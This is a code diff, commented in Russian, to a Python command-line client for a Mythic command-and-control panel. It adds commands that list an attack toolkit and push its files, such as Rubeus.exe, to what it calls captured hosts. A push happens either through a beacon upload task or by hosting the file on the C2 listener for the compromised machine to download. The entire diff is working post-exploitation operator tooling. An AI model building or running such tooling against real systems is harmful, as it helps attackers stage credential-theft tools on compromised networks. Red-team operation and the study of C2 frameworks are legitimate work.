@@ -35,6 +35,7 @@
   mythic-management credential list | add | update | remove <номер>
   mythic-management keylog list
   mythic-management host add | list | remove                 файл на слушателе: узел скачивает сам
+  mythic-management tool list | push | host                набор инструментов для захваченных узлов
   mythic-management token api-list | api-create | api-remove  токены API
   mythic-management token list | remove                       маркеры доступа узлов
   mythic-management operation show | list | create | use | update | log-list | log-add | log-resolve | webhook-test
@@ -62,6 +63,7 @@ import hashlib
 import json
 import os
 import platform
+import posixpath
 import re
 import shutil
 import signal
@@ -1266,26 +1268,51 @@ def cmd_shell(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
     return finish(panel, created, args)
 
 
-def cmd_upload(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
-    callback = panel.one(callback_query("display_id payload { payloadtype { name } }"), c=args.callback)
-    file_id = panel.upload(args.local)
+def upload_task(
+    panel: Panel,
+    callback_id: int,
+    file_id: str,
+    name: str,
+    remote: str,
+    args: argparse.Namespace,
+    extra: list[str] | None = None,
+) -> dict[str, Any]:
+    """Задача upload: маяк забирает файл из панели и записывает его на узел."""
+    callback = panel.one(
+        callback_query("display_id payload { payloadtype { name } }"), c=callback_id
+    )
     # параметры команды upload собираем из её описания у типа нагрузки маяка
-    params: dict[str, str] = kv_items(args.arg, "аргумент")
-    for item in command_parameters(panel, callback["payload"]["payloadtype"]["name"], "upload"):
+    params: dict[str, str] = kv_items(extra, "аргумент")
+    for item in command_parameters(
+        panel, callback["payload"]["payloadtype"]["name"], "upload"
+    ):
         if item["name"] in params:
             continue
         if item["type"] == "File":
             params[item["name"]] = file_id
         elif item["name"] in {"remote_path", "dest", "destination", "path"}:
-            params[item["name"]] = args.remote
+            params[item["name"]] = remote
         elif item["required"] and not item["default_value"] and item.get("choices"):
             params[item["name"]] = item["choices"][0]
     if file_id not in params.values():
         params["file_id"] = file_id
-    if args.remote not in params.values():
-        params["remote_path"] = args.remote
-    created = create_task(panel, args.callback, "upload", params, [(file_id, os.path.basename(args.local))])
-    result = finish(panel, created, args)
+    if remote not in params.values():
+        params["remote_path"] = remote
+    created = create_task(panel, callback_id, "upload", params, [(file_id, name)])
+    return finish(panel, created, args)
+
+
+def cmd_upload(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    file_id = panel.upload(args.local)
+    result = upload_task(
+        panel,
+        args.callback,
+        file_id,
+        os.path.basename(args.local),
+        args.remote,
+        args,
+        args.arg,
+    )
     return {"local": args.local, "remote": args.remote, **result}
 
 
@@ -1718,6 +1745,96 @@ def cmd_host_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
         "agent_file_id": file_id,
         "urls": urls,
     }
+
+
+# ---- набор инструментов платформы -------------------------------------------------------------
+
+TOOL_TAG = (
+    "BinTools"  # метка панели на файлах набора, ключ её данных — путь внутри набора
+)
+
+
+def tool_set(panel: Panel) -> dict[str, dict[str, Any]]:
+    """Файлы набора в панели: путь внутри набора → идентификатор файла, размер, контрольная сумма.
+
+    Набор кладёт платформа при подъёме экземпляра; поздняя метка пути перекрывает раннюю.
+    """
+    rows = panel.gql(
+        "query($n:String!){ tag(where:{tagtype:{name:{_eq:$n}}}, order_by:{id:asc}) { id data"
+        " filemeta_id } }",
+        n=TOOL_TAG,
+    )["tag"]
+    # у метки нет связи с файлом: какие файлы уже удалены из панели, спрашиваем отдельно
+    gone: set[int] = set()
+    if any(row.get("filemeta_id") for row in rows):
+        gone = {
+            int(row["id"])
+            for row in panel.gql(
+                "query($i:[Int!]){ filemeta(where:{id:{_in:$i}}) { id deleted } }",
+                i=[int(row["filemeta_id"]) for row in rows if row.get("filemeta_id")],
+            )["filemeta"]
+            if row.get("deleted")
+        }
+    found: dict[str, dict[str, Any]] = {}
+    for row in rows:
+        if row.get("filemeta_id") and int(row["filemeta_id"]) in gone:
+            continue
+        for path, data in (row.get("data") or {}).items():
+            if isinstance(data, dict) and data.get("agent_file_id"):
+                found[str(path)] = {**data, "path": str(path)}
+    return found
+
+
+def tool_file(panel: Panel, path: str) -> dict[str, Any]:
+    found = tool_set(panel)
+    if path not in found:
+        known = (
+            ", ".join(sorted(found))
+            or "ничего: набор кладёт платформа при подъёме экземпляра"
+        )
+        raise ToolError(f"в наборе нет файла «{path}»; в наборе: {known}")
+    return found[path]
+
+
+def cmd_tool_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    tools = [
+        {
+            "path": data["path"],
+            "agent_file_id": data.get("agent_file_id"),
+            "size": data.get("size"),
+            "sha256": data.get("sha256"),
+        }
+        for _, data in sorted(tool_set(panel).items())
+    ]
+    return {"tools": tools}
+
+
+def cmd_tool_push(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Файл набора — на узел маяка: маяк забирает его из панели и пишет на диск."""
+    tool = tool_file(panel, args.path)
+    result = upload_task(
+        panel,
+        args.callback,
+        str(tool["agent_file_id"]),
+        posixpath.basename(tool["path"]),
+        args.remote,
+        args,
+    )
+    return {"tool": tool["path"], "remote": args.remote, **result}
+
+
+def cmd_tool_host(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Файл набора — на слушателе: узел скачивает его сам по адресу из ответа."""
+    tool = tool_file(panel, args.path)
+    placed = argparse.Namespace(
+        profile=args.profile,
+        payload=None,
+        file=str(tool["agent_file_id"]),
+        url=args.url or "tools/" + posixpath.basename(tool["path"]),
+        alert=args.alert,
+        callback_host=args.callback_host,
+    )
+    return {**cmd_host_add(panel, placed), "tool": tool["path"]}
 
 
 # ---- операция и операторы -------------------------------------------------------------------
@@ -3353,6 +3470,33 @@ def build_parser() -> argparse.ArgumentParser:
         help="agent_file_id размещённой копии; без него берётся из host list по пути",
     )
     tool.add_argument("--url", required=True, help="путь, по которому файл размещён")
+    # набор инструментов платформы: файлы уже в панели экземпляра
+    tool_set_branch = branch(
+        "tool", "набор инструментов для захваченных узлов (его кладёт платформа)"
+    )
+    leaf(
+        tool_set_branch,
+        "list",
+        "файлы набора: путь внутри набора, размер, контрольная сумма",
+        cmd_tool_list,
+    )
+    tool = leaf(tool_set_branch, "push", "файл набора — на узел маяка", cmd_tool_push)
+    tool.add_argument("callback", type=int, help="номер маяка")
+    tool.add_argument("path", help="путь внутри набора, например Windows/Rubeus.exe")
+    tool.add_argument("remote", help="путь на узле")
+    wait_options(tool)
+    tool = leaf(
+        tool_set_branch,
+        "host",
+        "файл набора — на слушателе: адрес, по которому узел скачивает сам",
+        cmd_tool_host,
+    )
+    tool.add_argument("path", help="путь внутри набора, например Windows/Rubeus.exe")
+    tool.add_argument(
+        "--url", help="путь на слушателе (по умолчанию tools/<имя файла>)"
+    )
+    tool.add_argument("--profile", default="http", help="C2-профиль")
+    tool.add_argument("--alert", action="store_true", help="сообщать при скачивании")
     # ---- второй этап: управление
     # операция и операторы
     operation = branch("operation", "операция")
